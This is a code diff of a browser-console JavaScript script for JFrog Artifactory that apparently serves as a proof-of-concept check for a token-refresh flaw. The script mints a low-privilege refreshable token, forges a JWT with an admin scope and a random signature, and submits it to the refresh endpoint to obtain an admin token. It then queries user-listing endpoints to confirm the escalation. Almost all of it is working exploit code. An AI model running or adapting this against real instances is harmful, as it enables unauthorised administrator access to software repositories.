@@ -4,10 +4,18 @@
   const username = prompt("JFrog username:");
   if (!cmv || !username) return;
 
-  const decodeBase64Url = value => {
+  let lowToken = null;
+  let newTokenId = null;
+
+  const decodeJWTPart = value => {
     value = value.replace(/-/g, "+").replace(/_/g, "/");
     value += "=".repeat((4 - value.length % 4) % 4);
-    const bytes = Uint8Array.from(atob(value), c => c.charCodeAt(0));
+
+    const bytes = Uint8Array.from(
+      atob(value),
+      character => character.charCodeAt(0)
+    );
+
     return JSON.parse(new TextDecoder().decode(bytes));
   };
 
@@ -20,21 +28,19 @@
   const encodeJSON = value =>
     encodeBase64Url(new TextEncoder().encode(JSON.stringify(value)));
 
-  const call = async (url, options = {}) => {
+  const request = async (url, options = {}) => {
     const response = await fetch(url, {
       credentials: "omit",
       ...options
     });
+
     const body = await response.json().catch(() => ({}));
     return { response, body };
   };
 
-  let lowToken;
-  let newTokenId;
-
   try {
-    // Create a short-lived refreshable identity token.
-    const initial = await call("/artifactory/api/security/token", {
+    // Explicitly include both services in the initial token's audience.
+    const initial = await request("/artifactory/api/security/token", {
       method: "POST",
       headers: {
         "Accept": "application/json",
@@ -46,60 +52,93 @@
         username,
         scope: "applied-permissions/user",
         expires_in: "600",
-        refreshable: "true"
+        refreshable: "true",
+        audience: "jfrt@* jfac@*"
       })
     });
 
     result.initial_status = initial.response.status;
     result.initial_errors = initial.body.errors;
+
     lowToken = initial.body.access_token;
+    const refreshSecret = initial.body.refresh_token;
 
     if (lowToken) {
       try {
-        newTokenId = decodeBase64Url(lowToken.split(".")[1]).jti;
-      } catch {}
+        const initialClaims = decodeJWTPart(lowToken.split(".")[1]);
+        newTokenId = initialClaims.jti;
+
+        // Diagnostic fields only; no credential material.
+        result.initial_token = {
+          scope: initialClaims.scp,
+          audience: initialClaims.aud,
+          expiry: initialClaims.exp
+        };
+      } catch {
+        result.initial_token_decode = "failed";
+      }
     }
 
-    if (
-      initial.response.ok &&
-      lowToken &&
-      initial.body.refresh_token
-    ) {
-      const [header, payloadPart] = lowToken.split(".");
-      const claims = decodeBase64Url(payloadPart);
+    if (!initial.response.ok || !lowToken || !refreshSecret) {
+      result.note =
+        "Initial refreshable-token creation failed or returned no refresh secret.";
+      return result;
+    }
 
-      // Preserve the original header, kid, issuer, audience and subject.
-      claims.scp = "applied-permissions/admin";
-      claims.exp = Math.floor(Date.now() / 1000) + 60;
+    const [header, payloadPart] = lowToken.split(".");
+    const claims = decodeJWTPart(payloadPart);
 
-      const randomSignature = crypto.getRandomValues(new Uint8Array(256));
-      const forgedJWT =
-        `${header}.${encodeJSON(claims)}.${encodeBase64Url(randomSignature)}`;
+    // Preserve header/kid, issuer, subject and audience.
+    claims.scp = "applied-permissions/admin";
+    claims.exp = Math.floor(Date.now() / 1000) + 60;
 
-      const refreshed = await call("/artifactory/api/security/token", {
-        method: "POST",
-        headers: {
-          "Accept": "application/json",
-          "Content-Type": "application/x-www-form-urlencoded"
-        },
-        body: new URLSearchParams({
-          grant_type: "refresh_token",
-          refresh_token: initial.body.refresh_token,
-          access_token: forgedJWT
-        })
-      });
+    const invalidSignature =
+      encodeBase64Url(crypto.getRandomValues(new Uint8Array(256)));
 
-      const adminToken = refreshed.body.access_token;
+    const forgedJWT =
+      `${header}.${encodeJSON(claims)}.${invalidSignature}`;
 
-      Object.assign(result, {
-        refresh_status: refreshed.response.status,
-        scope: refreshed.body.scope,
-        admin_token_returned: typeof adminToken === "string",
-        refresh_errors: refreshed.body.errors
-      });
+    const refreshed = await request("/artifactory/api/security/token", {
+      method: "POST",
+      headers: {
+        "Accept": "application/json",
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      body: new URLSearchParams({
+        grant_type: "refresh_token",
+        refresh_token: refreshSecret,
+        access_token: forgedJWT
+      })
+    });
 
-      if (adminToken) {
-        const check = await fetch("/access/api/v2/users?limit=1", {
+    result.refresh_status = refreshed.response.status;
+    result.refresh_errors = refreshed.body.errors;
+
+    const adminToken = refreshed.body.access_token;
+    result.admin_token_returned = typeof adminToken === "string";
+
+    if (!adminToken) return result;
+
+    // Inspect only non-secret claims from the returned token.
+    try {
+      const adminClaims = decodeJWTPart(adminToken.split(".")[1]);
+      result.returned_token = {
+        scope: adminClaims.scp,
+        audience: adminClaims.aud,
+        expiry: adminClaims.exp
+      };
+    } catch {
+      result.returned_token_decode = "failed";
+    }
+
+    const validationEndpoints = {
+      access_users: "/access/api/v2/users?limit=1",
+      artifactory_users: "/artifactory/api/security/users"
+    };
+
+    for (const [name, url] of Object.entries(validationEndpoints)) {
+      try {
+        const check = await fetch(url, {
           credentials: "omit",
           headers: {
             "Accept": "application/json",
@@ -107,20 +146,25 @@
           }
         });
 
-        result.admin_read_status = check.status;
-        result.vulnerable = check.status === 200;
+        // Consume the body without displaying user information.
+        await check.arrayBuffer().catch(() => null);
+        result[name] = check.status;
+      } catch (error) {
+        result[name] = error.message;
       }
-    } else if (initial.response.ok) {
-      result.note =
-        "Refreshable-token creation unavailable; no refresh secret returned.";
     }
+
+    result.vulnerable =
+      result.access_users === 200 ||
+      result.artifactory_users === 200;
+
   } catch (error) {
     result.error = error.message;
   } finally {
-    // Revoke only the newly created low-privilege token.
+    // The initial token now has an Access-compatible audience.
     if (lowToken && newTokenId) {
       try {
-        const cleanup = await call(
+        const cleanup = await request(
           `/access/api/v1/tokens/${encodeURIComponent(newTokenId)}`,
           {
             method: "DELETE",
@@ -130,16 +174,19 @@
             }
           }
         );
+
         result.new_token_revoke_status = cleanup.response.status;
       } catch (error) {
         result.cleanup_error = error.message;
       }
     } else if (lowToken) {
       result.cleanup_error =
-        "Token created but its jti could not be determined; revoke manually.";
+        "Initial token created, but jti was unavailable; revoke manually.";
     }
+
+    // Ensure the returned object is printed even after an early return.
+    console.table(result);
   }
 
-  console.table(result);
   return result;
 })();
